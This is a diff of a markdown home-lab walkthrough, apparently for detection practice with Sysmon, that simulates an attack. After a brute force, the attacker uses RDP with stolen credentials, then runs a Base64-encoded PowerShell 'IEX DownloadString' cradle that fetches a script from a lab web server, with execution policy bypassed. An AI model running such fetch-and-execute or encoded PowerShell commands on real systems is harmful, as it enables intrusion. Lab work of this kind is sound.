@@ -21,7 +21,7 @@ From initial brute force attack, used the RDP access to run a Base64-encoded Pow
 <br><br>
 
 ## Before Running...
-* **Ensure Sysmon is running** (`index=sysmon`, check [Project Setup](../setup.md), part 5)
+* **Ensure Sysmon is running** (`index=sysmon`, check [Project Setup](../setup.md), Part 5)
     * In PowerShell:
  ```bash
         Get-Service Sysmon64
@@ -61,6 +61,7 @@ python3 -m http.server 8080
 <br>
 
 **Results:**
+
 ![Creating 'Malicious' Script](../images/make-powershell-script.png)
 * Keep this terminal open to have the web server running
 
@@ -86,6 +87,7 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 <br><br>
 
 ### RDP into the Victim Machine
+
 * Use the exploited credentials to RDP into the machine in Kali Linux Command Prompt:
 ```
 xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
@@ -101,6 +103,7 @@ xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
 <br>
 
 **Results:**
+
 ![RDP Command Prompt](../images/remote-desktop-to-w10vm.png)
 * Press `Enter` when prompts for `Domain:` (Not within a Domain), and for `Password:` input the user's exploited password credential (from brute force attack).
 * Opens a **remote window** with the Windows 10 VM's UI:
@@ -133,6 +136,14 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encod
     * IPv4 Address: `192.168.20.13`
     * Subnet Mask: `255.255.255.0`
     * Default Gateway: `None`
+
+<br><br>
+
+## Detection
+
+
+
+
 
 
 
